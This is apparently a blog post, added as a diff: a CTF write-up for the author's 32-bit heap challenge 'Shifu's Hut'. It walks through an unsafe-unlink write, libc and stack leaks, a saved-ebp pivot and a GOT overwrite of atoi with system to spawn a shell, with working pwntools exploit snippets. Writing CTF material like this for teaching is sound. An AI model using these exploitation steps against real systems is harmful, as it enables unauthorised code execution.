@@ -1,0 +1,115 @@
+---
+title: "Shifu's Hut - Unlink to GOT Overwrite"
+date: '2025-12-01'
+tags: ['pwn', 'binary exploitation', 'ctf', 'GOT', 'unlink', 'CyberFest25', '32-bit']
+draft: false
+images: []
+summary: 'a 32 bit heap challenge i made for CyberFest 25 , a faithful applestore remake , abuse the unsafe unlink for an arbitrary write , leak libc and the stack , then pivot a saved ebp trick into a direct GOT overwrite of atoi with system'
+authors: ['default']
+---
+
+## Solution
+
+Shifu's Hut is a challenge i built for CyberFest 25 . its basically my re themed version of the old
+applestore challenge , a little shop where you add items to a doubly linked backpack . every item is
+this struct :
+
+```c
+typedef struct item {
+    char *name;          /* offset 0 */
+    int   price;         /* offset 4 */
+    struct item *next;   /* offset 8 */
+    struct item *prev;   /* offset 12 */
+} item;
+```
+
+the menu lets you list , add , delete , list your backpack (cart) and checkout . its 32 bit , partial
+relro and no pie , so the GOT is writable and sits at a fixed address . that last part is important ,
+the GOT is gonna be my target .
+
+### the two bugs
+
+two things carry this whole exploit .
+
+bug 1 , the unsafe unlink in delete . when you remove an item it does the textbook linked list unlink
+with zero sanity checks :
+
+```c
+fd = to_del->next;
+bk = to_del->prev;
+if (bk != NULL) bk->next = fd;   // write #1
+if (fd != NULL) fd->prev = bk;   // write #2
+```
+
+if i control a node's next and prev pointers , then bk->next = fd becomes writing a value i control to
+an address i control . thats a write what where .
+
+bug 2 , a stack node leaking into the global list in checkout . when your cart total hits the magic
+number (2994 , which is six Sky Talismans at $499) , checkout pushes a stack allocated item into the
+global list . its name lives on the stack , and the cart prints name with a raw %s . so thats my read
+primitive , and the node's pointer fields are what drive the unlink .
+
+### step 1 - leak libc
+
+so i add six Sky Talismans to hit 2994 and checkout , which splices that stack node into the list .
+now when i list my backpack it reads that node's name with %s . if i overwrite the name field with the
+puts GOT entry , the cart prints me the live value of puts in libc
+
+```python
+for i in range(6):
+    add(3)
+checkout()
+
+leak = list(b"yA" + p32(elf.got['puts']) + p32(0) + p32(0))
+puts = u32(leak[:4])
+libc_base = puts - libc.symbols['puts']
+```
+
+### step 2 - leak the stack
+
+same primitive , but this time i point the name at environ in libc , which always holds a live stack
+address . that gives me a known stack pointer , and from it i can work out the saved ebp of the delete
+frame (fixed offset , found it in gdb)
+
+```python
+environ = libc_base + libc.symbols['environ']
+leak = list(b"yA" + p32(environ) + p32(0) + p32(0) + p32(0) + p32(0))
+stack = u32(leak[:4])
+delete_ebp = stack - 244 - 48      # delete's saved ebp
+```
+
+### step 3 - the saved ebp pivot
+
+heres the neat bit . instead of unlinking straight into the GOT (which only gives one awkward 4 byte
+write) , i use the unlink to overwrite the saved ebp of delete with the atoi GOT slot plus 20 .
+
+why ? because when delete returns , that value gets popped into ebp . back in the handler function ,
+the next menu input is read to ebp minus 0x20 ... which is now the atoi GOT entry . so the menu's own
+read turns into a clean direct write into the GOT . i basically turned the program's normal input into
+my write primitive
+
+```python
+delete(b'7' + b'A' + p32(elf.got['puts']) + b'BBBB' +
+       p32(delete_ebp-0xc) + p32(elf.got['atoi']+20))
+```
+
+### step 4 - overwrite atoi with system
+
+now that the read is landing in the GOT , i send /bin/sh , some filler , and the address of system so
+that the atoi GOT entry gets replaced with system . and the handler calls atoi on the very next menu
+read , but that input already starts with /bin/sh , so its really system("/bin/sh")
+
+```python
+system_addr = libc_base + libc.symbols['system']
+get_shell = b'/bin/sh\x00' + b'CCCCDD' + p32(system_addr)
+io.sendafter(b'> ', get_shell)
+io.interactive()
+```
+
+and we drop into a shell . the whole chain : controlled write via unlink -> pivot through a saved ebp
+-> turn the menu's own read into a GOT overwrite -> atoi becomes system -> system("/bin/sh") .
+applestore never gets old .
+
+---
+
+**Challenge files and exploit** are up on my pwn repo here → [pwn / cyberfest/shifus_hut](https://github.com/HammadAhmedCheema/pwn/tree/main/cyberfest/shifus_hut)
